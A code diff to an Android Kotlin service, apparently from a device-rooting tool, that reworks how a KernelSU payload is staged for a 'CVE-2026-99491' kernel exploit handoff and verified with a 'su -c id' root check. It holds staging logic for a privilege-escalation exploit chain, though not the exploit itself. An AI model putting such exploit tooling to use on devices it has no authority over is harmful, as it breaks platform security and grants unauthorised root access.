@@ -1292,10 +1292,6 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
         return dest
     }
 
-    private fun readAssetBounded(asset: String, maxBytes: Int): ByteArray? = runCatching {
-        context.assets.open(asset).use { readBoundedStream(it, maxBytes.toLong()) }
-    }.getOrNull()
-
     private fun stageCve99491KsuInputs(
         runDir: File,
         plan: List<String>,
@@ -1323,39 +1319,20 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
             callback.onLog("<s> error: KSU payload is unreadable or not a 64-bit arm64 ELF")
             return false
         }
-        val koBytes = Cve99491ModuleExtractor.extractModule(
-            payloadBytes, kmi, Cve99491.MAX_KO_BYTES,
-        )
-        if (koBytes == null || koBytes.isEmpty() || !Cve99491.isElfAarch64(koBytes)) {
-            callback.onLog("<s> error: KSU payload has no valid embedded ${kmi}_kernelsu.ko module")
-            return false
-        }
-        val symsBytes = readAssetBounded(Cve99491.SYMS_ASSET, Cve99491.MAX_SYMS_BYTES)
-        if (symsBytes == null || symsBytes.isEmpty()) {
-            callback.onLog("<s> error: bundled CVE-2026-99491 symbol asset is missing or unreadable")
-            return false
-        }
         if (!Cve99491.isValidPackageName(managerPackage)) {
             callback.onLog("<s> error: manager package name is not valid for the KSU handoff")
             return false
         }
+        /* Stage only the discovered manager ksud payload, executable inside
+         * the private 0711 run dir. The C handoff probes its late-load
+         * interface and lets ksud extract/load its own embedded module. */
         if (!Cve99491ServiceFs.createExclusive(
                 File(runDir, Cve99491.FILE_LIBKSUD).path,
-                Cve99491.MODE_INPUT,
+                Cve99491.MODE_BINARY,
                 payloadBytes,
-            ) ||
-            !Cve99491ServiceFs.createExclusive(
-                File(runDir, Cve99491.FILE_KO).path,
-                Cve99491.MODE_INPUT,
-                koBytes,
-            ) ||
-            !Cve99491ServiceFs.createExclusive(
-                File(runDir, Cve99491.FILE_SYMS).path,
-                Cve99491.MODE_INPUT,
-                symsBytes,
             )
         ) {
-            callback.onLog("<s> error: cannot stage KSU inputs in the run directory")
+            callback.onLog("<s> error: cannot stage KSU payload in the run directory")
             return false
         }
         return true
@@ -1721,7 +1698,7 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
                     return fail("KSU handoff did not report KSU_DONE rc=0")
                 }
                 val proof = runCaptureDirect(
-                    listOf("/data/adb/ksu/bin/su", "-c", "id"),
+                    listOf("/system/bin/su", "-c", "id"),
                     CVE99491_SU_TIMEOUT_MS,
                     Cve99491.fixedEnvironment(variant, runDir.path, handoffPackage),
                 )
